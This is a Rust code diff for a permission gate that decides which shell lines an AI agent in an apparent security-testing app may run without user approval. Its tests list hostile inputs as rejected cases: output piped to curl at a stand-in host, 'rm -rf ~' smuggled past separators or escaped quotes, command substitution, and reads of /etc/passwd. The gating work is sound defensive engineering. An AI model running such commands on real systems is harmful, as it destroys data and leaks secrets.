@@ -213,28 +213,301 @@ pub fn matched_risky_tool(req: &Value) -> Option<&'static str> {
     })
 }
 
-/// The app reaches its own tools through `revb` in a shell, so a command that is
-/// exactly one `revb` invocation counts as the app's own work. Anything else —
-/// a pipe, a second command, a redirection — is a shell the user has to approve.
-pub fn is_own_cli(command: &str) -> bool {
-    let command = command.trim();
-    if command.is_empty() {
-        return false;
+/// Programs a pipe may lead into: they only read what `revb` printed and print a
+/// derived text. (`sort` could write a file, so no reader is given a path: see
+/// [`is_reader_char`].)
+const OUTPUT_READERS: [&str; 8] = ["head", "tail", "grep", "jq", "sort", "uniq", "wc", "cut"];
+/// Redirections of stderr and of stdout to the void, as the CLI's guidance writes them.
+const HARMLESS_REDIRECTS: [&str; 3] = ["2>&1", "2>/dev/null", ">/dev/null"];
+
+/// Stands in for a character inside quotes, where the shell takes every character as
+/// itself.
+const QUOTED: char = '\u{1}';
+
+/// `command` with every character inside quotes replaced by [`QUOTED`], so a look for
+/// a character the shell acts on sees only those it would act on. It has just as many
+/// characters as `command`: a position in one is the same position in the other.
+/// `None` when a quote is left open, or a double-quoted part holds a `$` or a backtick,
+/// which the shell would replace with something else.
+fn mask_quotes(command: &str) -> Option<String> {
+    let mut masked = String::with_capacity(command.len());
+    let mut quote: Option<char> = None;
+    let mut chars = command.chars();
+    while let Some(c) = chars.next() {
+        match (quote, c) {
+            (None, '\'' | '"') => {
+                quote = Some(c);
+                masked.push(QUOTED);
+            }
+            // A backslash outside quotes makes the next character literal, so an
+            // escaped quote opens nothing: reading it as a quote would hide what
+            // the shell runs between it and the next one.
+            (None, '\\') => {
+                chars.next()?;
+                masked.push(QUOTED);
+                masked.push(QUOTED);
+            }
+            (None, _) => masked.push(c),
+            (Some(open), c) if c == open => {
+                quote = None;
+                masked.push(QUOTED);
+            }
+            (Some('"'), '$' | '`') => return None,
+            (Some('"'), '\\') => {
+                chars.next()?;
+                masked.push(QUOTED);
+                masked.push(QUOTED);
+            }
+            (Some(_), _) => masked.push(QUOTED),
+        }
     }
-    // Reject the metacharacters a second command hides behind.
-    if command.chars().any(|c| {
-        matches!(
-            c,
-            ';' | '|' | '&' | '`' | '<' | '>' | '(' | ')' | '$' | '\n'
-        )
-    }) {
-        return false;
+    quote.is_none().then_some(masked)
+}
+
+/// Where in bytes the `at`-th character of `text` begins; the length once `at` is past
+/// the end.
+fn byte_at(text: &str, at: usize) -> usize {
+    text.char_indices()
+        .map(|(offset, _)| offset)
+        .nth(at)
+        .unwrap_or(text.len())
+}
+
+/// The line between its `;` and `&&`, trimmed and without empty parts. `masked` is the
+/// line from [`mask_quotes`], so a separator inside quotes does not cut.
+fn cut_at_separators<'a>(command: &'a str, masked: &str) -> Vec<&'a str> {
+    let masked: Vec<char> = masked.chars().collect();
+    let mut parts = Vec::new();
+    let mut from = 0;
+    let mut at = 0;
+    while at < masked.len() {
+        let separator = if masked[at] == ';' {
+            1
+        } else if masked[at] == '&' && masked.get(at + 1) == Some(&'&') {
+            2
+        } else {
+            at += 1;
+            continue;
+        };
+        parts.push(command[byte_at(command, from)..byte_at(command, at)].trim());
+        from = at + separator;
+        at = from;
     }
-    let Some(first) = command.split_whitespace().next() else {
-        return false;
+    parts.push(command[byte_at(command, from)..].trim());
+    parts.retain(|part| !part.is_empty());
+    parts
+}
+
+/// The parts of a shell line that are each the app's own work, in order; `None` as
+/// soon as one is not. The line is cut at every `;` and `&&` outside quotes.
+pub fn own_cli_parts(command: &str) -> Option<Vec<&str>> {
+    let masked = mask_quotes(command)?;
+    let parts = cut_at_separators(command, &masked);
+    parts.iter().all(|part| is_own_part(part)).then_some(parts)
+}
+
+/// Whether the app may run this shell line by itself. Every part of it has to be a
+/// `revb` command, an `echo` of plain words or a `cd` to a plain folder, and one of
+/// them a `revb` command. The wrappers the CLI's own guidance puts around a command
+/// make no difference: at the end a harmless redirection, or a pipe into a program
+/// that only reads. Inside quotes a character is only itself, so a finding's body may
+/// have line breaks. Anything else — a program that acts, a file, a heredoc — is a
+/// shell the user has to approve.
+pub fn own_cli_line(command: &str) -> bool {
+    own_cli_parts(command)
+        .is_some_and(|parts| parts.iter().any(|part| part_revb_command(part).is_some()))
+}
+
+fn is_own_part(part: &str) -> bool {
+    if let Some(folder) = part.strip_prefix("cd ").map(str::trim) {
+        return is_plain_folder(folder);
+    }
+    if let Some(words) = part.strip_prefix("echo ") {
+        return is_plain_words(words.trim());
+    }
+    part_revb_command(part).is_some()
+}
+
+/// The characters the shell acts on where they are not quoted.
+fn is_shell_syntax(c: char) -> bool {
+    matches!(
+        c,
+        ';' | '|' | '&' | '`' | '<' | '>' | '(' | ')' | '$' | '\n'
+    )
+}
+
+/// The `revb` command inside one part of a line ([`own_cli_line`]), without wrappers.
+pub fn part_revb_command(part: &str) -> Option<&str> {
+    let masked = mask_quotes(part)?;
+    let core = without_readers(&masked);
+    let first = core.split_whitespace().next()?;
+    // Bare `revb` resolves through the app's PATH and an absolute path names one
+    // program. A relative path would run whatever sits in the folder a `cd` named.
+    let is_revb = match first {
+        "revb" => true,
+        other => other.starts_with('/') && other.rsplit('/').next() == Some("revb"),
     };
-    // `/opt/homebrew/bin/revb` and `./revb` are the same program.
-    first.rsplit('/').next() == Some("revb")
+    (is_revb && !core.chars().any(is_shell_syntax))
+        .then(|| &part[..byte_at(part, core.chars().count())])
+}
+
+/// `masked` without the redirections and readers at its end.
+fn without_readers(mut rest: &str) -> &str {
+    // The last wrapper comes off first; a `revb` call cannot end with one of these.
+    loop {
+        let end = rest.trim_end();
+        let unwrapped = HARMLESS_REDIRECTS
+            .iter()
+            .find_map(|redirect| end.strip_suffix(redirect))
+            .or_else(|| {
+                let (command, reader) = end.rsplit_once('|')?;
+                let mut words = reader.split_whitespace();
+                (words
+                    .next()
+                    .is_some_and(|word| OUTPUT_READERS.contains(&word))
+                    && words.all(|word| word.chars().all(is_reader_char)))
+                .then_some(command)
+            });
+        match unwrapped {
+            Some(unwrapped) if unwrapped.len() < rest.len() => rest = unwrapped.trim_end(),
+            _ => break,
+        }
+    }
+    rest
+}
+
+/// The `revb` command a line holds, when it holds exactly one ([`own_cli_line`]).
+pub fn own_cli_command(command: &str) -> Option<&str> {
+    let parts = own_cli_parts(command)?;
+    let mut commands = parts.iter().filter_map(|part| part_revb_command(part));
+    let only = commands.next()?;
+    commands.next().is_none().then_some(only)
+}
+
+/// Whether the app may run this shell line by itself ([`own_cli_line`]).
+pub fn is_own_cli(command: &str) -> bool {
+    own_cli_line(command)
+}
+
+/// Every `revb call` on a line the app may run by itself: the tool each names and the
+/// JSON it was given (`None` when the arguments are flags or not JSON).
+pub fn own_cli_calls(command: &str) -> Vec<(String, Option<Value>)> {
+    own_cli_parts(command)
+        .unwrap_or_default()
+        .iter()
+        .filter_map(|part| call_of(part_revb_command(part)?))
+        .collect()
+}
+
+/// The first `revb call` on a line ([`own_cli_calls`]).
+pub fn own_cli_call(command: &str) -> Option<(String, Option<Value>)> {
+    own_cli_calls(command).into_iter().next()
+}
+
+fn call_of(command: &str) -> Option<(String, Option<Value>)> {
+    let masked = mask_quotes(command)?;
+    let words = words_of(&masked);
+    let word = |at: usize| {
+        words
+            .get(at)
+            .map(|(from, to)| &command[byte_at(command, *from)..byte_at(command, *to)])
+    };
+    let program = word(0)?;
+    if !program.ends_with("revb") || word(1) != Some("call") {
+        return None;
+    }
+    let tool = word(2)?.to_owned();
+    // Everything after the tool name is its argument: one quoted JSON, or flags.
+    let argument = match (words.get(3), words.last()) {
+        (Some((from, _)), Some((_, to))) => {
+            Some(&command[byte_at(command, *from)..byte_at(command, *to)])
+        }
+        _ => None,
+    };
+    Some((
+        tool,
+        argument.and_then(|argument| serde_json::from_str(&unquote(argument)).ok()),
+    ))
+}
+
+/// Where each word of `masked` begins and ends, counted in characters. A word ends at
+/// whitespace, and nothing inside quotes is whitespace once it is masked.
+fn words_of(masked: &str) -> Vec<(usize, usize)> {
+    let mut words = Vec::new();
+    let mut start = None;
+    for (at, c) in masked.chars().chain([' ']).enumerate() {
+        if c.is_whitespace() {
+            if let Some(from) = start.take() {
+                words.push((from, at));
+            }
+        } else if start.is_none() {
+            start = Some(at);
+        }
+    }
+    words
+}
+
+/// A shell word as the program receives it: without the quotes around it, and with the
+/// escapes a double-quoted word allows undone.
+fn unquote(argument: &str) -> String {
+    let inner = || &argument[1..argument.len() - 1];
+    match argument.chars().next() {
+        Some('\'') if argument.len() > 1 && argument.ends_with('\'') => inner().to_owned(),
+        Some('"') if argument.len() > 1 && argument.ends_with('"') => {
+            let mut out = String::with_capacity(argument.len());
+            let mut chars = inner().chars();
+            while let Some(c) = chars.next() {
+                if c == '\\' {
+                    if let Some(escaped) = chars.next() {
+                        out.push(escaped);
+                    }
+                } else {
+                    out.push(c);
+                }
+            }
+            out
+        }
+        _ => argument.to_owned(),
+    }
+}
+
+/// `text` without one pair of matching quotes around it.
+fn without_quotes(text: &str) -> &str {
+    text.strip_prefix('"')
+        .and_then(|text| text.strip_suffix('"'))
+        .or_else(|| {
+            text.strip_prefix('\'')
+                .and_then(|text| text.strip_suffix('\''))
+        })
+        .unwrap_or(text)
+}
+
+/// Words an `echo` may print: plain characters, optionally inside one pair of quotes.
+fn is_plain_words(words: &str) -> bool {
+    let words = without_quotes(words);
+    !words.is_empty() && words.chars().all(is_plain_argument_char)
+}
+
+/// A folder a `cd` may name: plain characters, optionally inside one pair of quotes.
+fn is_plain_folder(folder: &str) -> bool {
+    let unquoted = without_quotes(folder);
+    !unquoted.is_empty()
+        && unquoted
+            .chars()
+            .all(|c| c == '/' || is_plain_argument_char(c))
+}
+
+/// What a reader may be given: what is inside quotes (the shell takes it as written),
+/// or a plain character that is not `/`. Without a slash nothing names a file outside
+/// the working folder, so no reader reads one and `sort` writes none.
+fn is_reader_char(c: char) -> bool {
+    c == QUOTED || c != '/' && is_plain_argument_char(c)
+}
+
+/// Letters, digits and the punctuation a path, a number or a search word is made of:
+/// no quotes, so nothing here can open a subshell or run a second command.
+fn is_plain_argument_char(c: char) -> bool {
+    c.is_ascii_alphanumeric() || " -._~+@,=:%".contains(c) || !c.is_ascii() && c.is_alphanumeric()
 }
 
 pub fn is_risky_tool_request(req: &Value) -> bool {
@@ -377,7 +650,7 @@ mod tests {
     }
 
     #[test]
-    fn 항상_위험한_툴은_메서드와_무관하게_매칭된다() {
+    fn always_risky_tools_match_regardless_of_method() {
         assert_eq!(
             matched_risky_tool(&req("mcp__rever-traffic__intruder_run", "Intruder")),
             Some("intruder_run")
@@ -389,7 +662,7 @@ mod tests {
     }
 
     #[test]
-    fn 메서드_게이트_툴은_get_head면_안전으로_통과한다() {
+    fn method_gated_tools_pass_as_safe_for_get_and_head() {
         assert_eq!(
             matched_risky_tool(&req_with(
                 "mcp__rever-traffic__replay_request",
@@ -405,7 +678,7 @@ mod tests {
     }
 
     #[test]
-    fn 메서드_게이트_툴은_비멱등_메서드면_위험으로_매칭된다() {
+    fn method_gated_tools_match_as_risky_for_non_idempotent_methods() {
         assert_eq!(
             matched_risky_tool(&req_with(
                 "x",
@@ -425,7 +698,7 @@ mod tests {
     }
 
     #[test]
-    fn 실제_툴_스키마의_overrides_modifications_method를_읽는다() {
+    fn reads_overrides_and_modifications_method_of_real_tool_schemas() {
         assert_eq!(
             matched_risky_tool(&req_with(
                 "x",
@@ -461,7 +734,7 @@ mod tests {
     }
 
     #[test]
-    fn 메서드를_알_수_없으면_안전하게_위험으로_취급한다() {
+    fn unknown_method_is_safely_treated_as_risky() {
         assert_eq!(
             matched_risky_tool(&req_with("x", "replay_request", json!({}))),
             Some("replay_request")
@@ -473,7 +746,7 @@ mod tests {
     }
 
     #[test]
-    fn 위험_목록에_없는_툴은_매칭되지_않는다() {
+    fn tools_not_in_risky_list_do_not_match() {
         assert_eq!(
             matched_risky_tool(&req("mcp__rever-traffic__list_requests", "List")),
             None
@@ -482,7 +755,7 @@ mod tests {
     }
 
     #[test]
-    fn 평면_중첩_method를_모두_읽는다() {
+    fn reads_both_flat_and_nested_method() {
         assert_eq!(extract_method(&json!({ "method": "POST" })), Some("POST"));
         assert_eq!(
             extract_method(&json!({ "request": { "method": "PUT" } })),
@@ -493,7 +766,7 @@ mod tests {
     }
 
     #[test]
-    fn 메서드와_무관하게_게이트_대상_툴이면_true다() {
+    fn true_for_gated_tools_regardless_of_method() {
         assert!(is_gated_tool_request(&req_with(
             "x",
             "mcp__rever-traffic__repeater_send",
@@ -510,7 +783,7 @@ mod tests {
     }
 
     #[test]
-    fn curl_wget_실행은_메서드와_무관하게_위험이다() {
+    fn running_curl_or_wget_is_risky_regardless_of_method() {
         assert_eq!(
             matched_risky_tool(&bash("curl -s -X POST http://localhost:8779/")),
             Some("shell_http")
@@ -526,7 +799,7 @@ mod tests {
     }
 
     #[test]
-    fn 루프_서브셸_파이프_안의_curl도_잡는다() {
+    fn catches_curl_inside_loops_subshells_and_pipes() {
         assert_eq!(
             matched_risky_tool(&bash(
                 "for i in $(seq 1 3); do c=$(curl -s http://x.io/); done"
@@ -540,7 +813,7 @@ mod tests {
     }
 
     #[test]
-    fn 인라인_python_node_http_스크립트도_잡는다() {
+    fn catches_inline_python_and_node_http_scripts() {
         assert_eq!(
             matched_risky_tool(&bash(
                 "python3 -c \"import requests; requests.post('http://x.io')\""
@@ -554,14 +827,14 @@ mod tests {
     }
 
     #[test]
-    fn curl이_인자로만_등장하는_명령은_위험이_아니다() {
+    fn command_with_curl_only_as_argument_is_not_risky() {
         assert_eq!(matched_risky_tool(&bash("grep -rn curl src/")), None);
         assert_eq!(matched_risky_tool(&bash("git status")), None);
         assert_eq!(matched_risky_tool(&bash("cat curl-notes.md")), None);
     }
 
     #[test]
-    fn 게이트_대상이라_allow_once_세션_허용_키를_쓰고_대상_host를_보여준다() {
+    fn gated_so_uses_allow_once_session_key_and_shows_target_host() {
         let r = bash("curl -X POST http://localhost:8779/api");
         assert_eq!(gated_tool_name(&r), Some("shell_http"));
         assert_eq!(choose_allow_option(&r), "allow");
@@ -572,7 +845,7 @@ mod tests {
     }
 
     #[test]
-    fn 메서드와_무관하게_게이트_툴_이름을_돌려준다() {
+    fn returns_gated_tool_name_regardless_of_method() {
         assert_eq!(
             gated_tool_name(&req_with(
                 "x",
@@ -592,7 +865,7 @@ mod tests {
     }
 
     #[test]
-    fn 게이트_대상_툴은_세션_규칙이_남지_않도록_allow_once를_고른다() {
+    fn gated_tools_pick_allow_once_so_no_session_rule_remains() {
         assert_eq!(choose_allow_option(&req("x", "intruder_run")), "allow");
         // GET 자동승인이 allow_always면 이후 POST까지 세션 전체가 허용돼 버린다
         assert_eq!(
@@ -606,7 +879,7 @@ mod tests {
     }
 
     #[test]
-    fn 일반_툴은_기존처럼_allow_always를_고른다() {
+    fn regular_tools_pick_allow_always_as_before() {
         assert_eq!(
             choose_allow_option(&req("x", "list_requests")),
             "allow_always"
@@ -614,7 +887,7 @@ mod tests {
     }
 
     #[test]
-    fn 게이트_대상_툴에서_고른_allow_always를_allow_once로_낮춘다() {
+    fn downgrades_allow_always_to_allow_once_for_gated_tools() {
         assert_eq!(
             sanitize_selection(&req("x", "burst_send"), "allow_always"),
             "allow"
@@ -622,7 +895,7 @@ mod tests {
     }
 
     #[test]
-    fn 그_외_선택은_그대로_둔다() {
+    fn leaves_other_selections_unchanged() {
         assert_eq!(
             sanitize_selection(&req("x", "burst_send"), "reject"),
             "reject"
@@ -634,7 +907,7 @@ mod tests {
     }
 
     #[test]
-    fn ui_왕복이_실패하면_위험_툴은_거부한다() {
+    fn rejects_risky_tools_when_ui_round_trip_fails() {
         assert_eq!(fallback_option(&req("x", "lfi_probe")), "reject");
         assert_eq!(
             fallback_option(&req_with(
@@ -647,7 +920,7 @@ mod tests {
     }
 
     #[test]
-    fn 위험하지_않은_요청은_허용하되_게이트_툴은_allow_once로_남긴다() {
+    fn allows_safe_requests_but_keeps_gated_tools_at_allow_once() {
         assert_eq!(fallback_option(&req("x", "list_requests")), "allow_always");
         assert_eq!(
             fallback_option(&req_with(
@@ -660,7 +933,7 @@ mod tests {
     }
 
     #[test]
-    fn url에서_host를_뽑는다() {
+    fn extracts_host_from_url() {
         assert_eq!(
             extract_target_host(&json!({ "url": "https://api.example.com/v3/order" })),
             Some("api.example.com".to_owned())
@@ -672,7 +945,7 @@ mod tests {
     }
 
     #[test]
-    fn overrides_modifications_url에서도_host를_뽑는다() {
+    fn extracts_host_from_overrides_and_modifications_url_too() {
         assert_eq!(
             extract_target_host(&json!({ "overrides": { "url": "https://evil.test/x" } })),
             Some("evil.test".to_owned())
@@ -684,7 +957,7 @@ mod tests {
     }
 
     #[test]
-    fn host_필드나_잘못된_url도_처리한다() {
+    fn handles_host_field_and_invalid_url() {
         assert_eq!(
             extract_target_host(&json!({ "host": "cdn.example.com" })),
             Some("cdn.example.com".to_owned())
@@ -696,7 +969,7 @@ mod tests {
     // --- Not in the TypeScript tests: JavaScript behavior the port has to keep. ---
 
     #[test]
-    fn base_url과_기본_포트와_null_url을_자바스크립트처럼_다룬다() {
+    fn handles_base_url_default_port_and_null_url_like_javascript() {
         assert_eq!(
             extract_target_host(&json!({ "baseUrl": "http://files.test:8080/static" })),
             Some("files.test:8080".to_owned())
@@ -734,7 +1007,7 @@ mod tests {
     }
 
     #[test]
-    fn 명령어_속_url은_따옴표와_괄호에서_끊긴다() {
+    fn url_in_command_ends_at_quotes_and_parens() {
         assert_eq!(
             extract_target_host(&json!({ "command": "c=$(curl -s 'https://q.test:8443/a b')" })),
             Some("q.test:8443".to_owned())
@@ -748,7 +1021,7 @@ mod tests {
     }
 
     #[test]
-    fn 최상위_null_method는_래퍼를_가리고_배열_입력은_무시한다() {
+    fn top_level_null_method_shadows_wrapper_and_array_input_is_ignored() {
         assert_eq!(
             extract_method(&json!({ "method": null, "request": { "method": "GET" } })),
             None
@@ -760,7 +1033,7 @@ mod tests {
     }
 
     #[test]
-    fn 셸_http_판정은_명령_위치와_줄_경계를_본다() {
+    fn shell_http_check_looks_at_command_position_and_line_boundaries() {
         for command in [
             "curl",
             "sudo curl -I https://a.test",
@@ -805,7 +1078,7 @@ mod tests {
     }
 
     #[test]
-    fn 건초더미는_소문자이고_빠진_필드는_빈_문자열이다() {
+    fn haystack_is_lowercase_and_missing_fields_are_empty_strings() {
         assert_eq!(
             tool_haystack(&req("MCP__X__Intruder_Run", "Title")),
             "mcp__x__intruder_run title"
@@ -823,7 +1096,7 @@ mod tests {
     }
 
     #[test]
-    fn 문자열이_아닌_title도_위험_툴_이름을_숨기지_못한다() {
+    fn non_string_title_cannot_hide_risky_tool_name() {
         let r = json!({
             "options": acp_options(),
             "toolCall": { "toolCallId": 7, "title": ["intruder_run"] }
@@ -834,7 +1107,7 @@ mod tests {
 
     // Expected values are what the TypeScript prints for the same JSON (run with bun).
     #[test]
-    fn 문자열이_아닌_필드는_자바스크립트의_문자열_변환대로_건초더미에_들어간다() {
+    fn non_string_fields_enter_haystack_via_javascript_string_conversion() {
         let hay = |tool_call: Value| tool_haystack(&json!({ "toolCall": tool_call }));
         assert_eq!(
             hay(json!({ "toolCallId": 7, "title": ["intruder_run"] })),
@@ -870,7 +1143,7 @@ mod tests {
     }
 
     #[test]
-    fn 옵션이_없거나_깨져_있어도_패닉_없이_빈_문자열이나_첫_옵션을_돌려준다() {
+    fn missing_or_broken_options_return_empty_or_first_option_without_panic() {
         for broken in [
             json!(null),
             json!("x"),
@@ -891,7 +1164,7 @@ mod tests {
     }
 
     #[test]
-    fn 선호_옵션_id가_비어_있으면_allow로_시작하는_다른_옵션을_고른다() {
+    fn picks_other_allow_prefixed_option_when_preferred_option_id_empty() {
         let r = json!({
             "toolCall": { "toolCallId": "x", "title": "list_requests" },
             "options": [
@@ -916,7 +1189,7 @@ mod tests {
     }
 
     #[test]
-    fn revb_한_번짜리_명령만_앱_자신의_일로_본다() {
+    fn only_single_revb_command_counts_as_app_own_work() {
         assert!(is_own_cli("revb list"));
         assert!(is_own_cli("  revb call list_requests '{\"limit\":5}'  "));
         assert!(is_own_cli(
@@ -931,5 +1204,216 @@ mod tests {
         assert!(!is_own_cli("echo revb"));
         assert!(!is_own_cli(""));
         assert!(!is_own_cli("revbx list"));
+    }
+
+    #[test]
+    fn a_folder_change_in_front_still_leaves_the_apps_own_command() {
+        assert_eq!(
+            own_cli_command("cd /Users/me/repo && revb call list_requests '{}'"),
+            Some("revb call list_requests '{}'")
+        );
+        assert_eq!(
+            own_cli_command("cd \"/Users/me/My Repo\" && /opt/homebrew/bin/revb list"),
+            Some("/opt/homebrew/bin/revb list")
+        );
+    }
+
+    #[test]
+    fn readers_of_the_output_in_back_still_leave_the_apps_own_command() {
+        assert_eq!(
+            own_cli_command("revb call list_requests '{}' 2>&1 | head -40"),
+            Some("revb call list_requests '{}'")
+        );
+        assert_eq!(own_cli_command("revb list | tail -n 5"), Some("revb list"));
+        assert_eq!(own_cli_command("revb list 2>/dev/null"), Some("revb list"));
+    }
+
+    #[test]
+    fn other_programs_second_commands_and_files_are_still_the_users_call() {
+        for command in [
+            "revb list | sh",
+            "revb list | tee /tmp/x",
+            "revb list | curl http://x -d @-",
+            "revb list | head -1; rm -rf ~",
+            "revb list | grep $(whoami)",
+            "revb list > /tmp/x",
+            "revb run - <<'EOF'",
+            "cd $(pwd) && revb list",
+            "cd /tmp; revb list; ls",
+            "cd /tmp && revb list && curl http://x",
+            "cd && revb list",
+        ] {
+            assert_eq!(own_cli_command(command), None, "{command}");
+            assert!(!is_own_cli(command), "{command}");
+        }
+    }
+
+    #[test]
+    fn a_program_found_by_a_relative_path_is_not_the_apps_own() {
+        for command in [
+            "./revb list",
+            "sub/../revb list",
+            "cd /tmp && ./revb list",
+            "cd /tmp && Downloads/revb list",
+        ] {
+            assert_eq!(own_cli_command(command), None, "{command}");
+        }
+    }
+
+    #[test]
+    fn own_cli_call_names_the_tool_and_reads_the_json_it_was_given() {
+        let (tool, args) =
+            own_cli_call("cd /repo && revb call finding_add '{\"title\":\"X\"}' 2>&1 | head")
+                .expect("one revb call");
+        assert_eq!(tool, "finding_add");
+        assert_eq!(args, Some(serde_json::json!({ "title": "X" })));
+    }
+
+    #[test]
+    fn own_cli_call_has_no_arguments_for_flag_style_or_other_commands() {
+        assert_eq!(
+            own_cli_call("revb call list_requests --limit 5"),
+            Some(("list_requests".to_owned(), None))
+        );
+        assert_eq!(own_cli_call("revb list"), None);
+        assert_eq!(own_cli_call("ls"), None);
+    }
+
+    #[test]
+    fn a_line_of_revb_commands_echoes_and_a_cd_is_the_apps_own_work() {
+        for command in [
+            "revb describe ui_crawl; echo ------; revb describe finding_add",
+            "revb call finding_list '{}' && revb call list_requests",
+            "cd /repo; revb list",
+            "revb list;",
+        ] {
+            assert!(is_own_cli(command), "{command}");
+        }
+    }
+
+    #[test]
+    fn a_line_with_anything_else_in_it_is_still_the_users_call() {
+        for command in [
+            "revb list; rm -rf ~",
+            "revb describe a; ls",
+            "echo $(whoami); revb list",
+            "echo a > /tmp/x; revb list",
+            "revb run - <<'EOF'; revb list",
+        ] {
+            assert!(!is_own_cli(command), "{command}");
+        }
+    }
+
+    #[test]
+    fn own_cli_calls_reads_every_call_on_the_line() {
+        let calls = own_cli_calls(
+            "echo ---; revb call finding_add '{\"title\":\"A\"}'; revb call list_requests '{}' | head -3",
+        );
+        assert_eq!(
+            calls
+                .iter()
+                .map(|(tool, _)| tool.as_str())
+                .collect::<Vec<_>>(),
+            ["finding_add", "list_requests"]
+        );
+        assert_eq!(calls[0].1, Some(serde_json::json!({ "title": "A" })));
+        assert!(own_cli_calls("revb describe finding_add; revb list").is_empty());
+    }
+
+    #[test]
+    fn a_finding_with_line_breaks_in_its_body_is_the_apps_own_work() {
+        let command = "revb call finding_add '{\"title\":\"X\",\"body\":\"- first\\n- second; with a | in it\"}'\n";
+        assert!(is_own_cli(command));
+        assert_eq!(
+            own_cli_calls(command),
+            [(
+                "finding_add".to_owned(),
+                Some(serde_json::json!({
+                    "title": "X",
+                    "body": "- first\n- second; with a | in it"
+                }))
+            )]
+        );
+        assert_eq!(
+            own_cli_command("revb call x '{\"q\":\"a|b\"}' | head -3"),
+            Some("revb call x '{\"q\":\"a|b\"}'")
+        );
+    }
+
+    #[test]
+    fn double_quoted_json_is_read_unless_the_shell_would_change_it() {
+        assert_eq!(
+            own_cli_call("revb call finding_add \"{\\\"title\\\":\\\"X\\\"}\""),
+            Some((
+                "finding_add".to_owned(),
+                Some(serde_json::json!({ "title": "X" }))
+            ))
+        );
+        assert!(
+            !is_own_cli("revb call x \"{\\\"a\\\":\\\"$(whoami)\\\"}\""),
+            "a $ in double quotes"
+        );
+        assert!(
+            !is_own_cli("revb call x \"`id`\""),
+            "a backtick in double quotes"
+        );
+        // Inside single quotes the shell leaves those alone too.
+        assert!(is_own_cli("revb call x '{\"a\":\"$(whoami)\"}'"));
+    }
+
+    #[test]
+    fn a_command_after_a_closing_quote_or_an_open_quote_is_the_users_call() {
+        for command in [
+            "revb call x '{}'\nrm -rf ~",
+            "revb call x '{}'; rm -rf ~",
+            "revb call x 'a''; rm -rf ~' ; ls",
+            "revb call x '{\"a\":\"b",
+            "echo 'unterminated; revb list",
+        ] {
+            assert!(!is_own_cli(command), "{command:?}");
+        }
+    }
+
+    #[test]
+    fn an_escaped_quote_outside_quotes_does_not_open_a_quote() {
+        // To the shell `\';` is a literal quote and then a separator, so `rm` would run.
+        // Read as a quote that stays open until the next one, the line would pass.
+        let command = "revb call x \\'; rm -rf ~ ; echo \\'; revb list";
+        assert!(!is_own_cli(command));
+        // In a word it is only a character.
+        assert!(is_own_cli("revb call x a\\'b"));
+    }
+
+    #[test]
+    fn a_reader_may_take_a_quoted_program_or_plain_options() {
+        for command in [
+            "revb call raw_http '{}' | jq -c '[.sent, .status, .headers[\"content-type\"]]'",
+            "revb call list_requests '{}' | jq -r '.[] | select(.url | contains(\"/api/orders\")) | [.requestId] | @tsv'",
+            "revb call list_requests '{}' | grep -B3 -A3 '/api/orders\"' | head -60",
+            "revb call list_requests '{}' | jq -r '.[].url' | sort -u",
+            "revb call list_requests '{}' | grep -e '\"url\"' -e '\"method\"'",
+            "revb call path_probe '{}' | jq '.interesting | length'",
+        ] {
+            assert!(is_own_cli(command), "{command}");
+        }
+    }
+
+    #[test]
+    fn a_reader_may_neither_write_a_file_nor_read_one_nor_expand() {
+        for command in [
+            "revb list | sort -o /tmp/x",
+            "revb list | sort --output=/tmp/x",
+            "revb list | grep -f /etc/passwd x",
+            "revb list | grep \"$(id)\"",
+            "revb list | jq -r . /etc/passwd",
+        ] {
+            assert!(!is_own_cli(command), "{command}");
+        }
+    }
+
+    #[test]
+    fn own_cli_command_is_the_revb_command_of_a_line_that_has_exactly_one() {
+        assert_eq!(own_cli_command("cd /repo; revb list"), Some("revb list"));
+        assert_eq!(own_cli_command("revb describe a; revb describe b"), None);
     }
 }
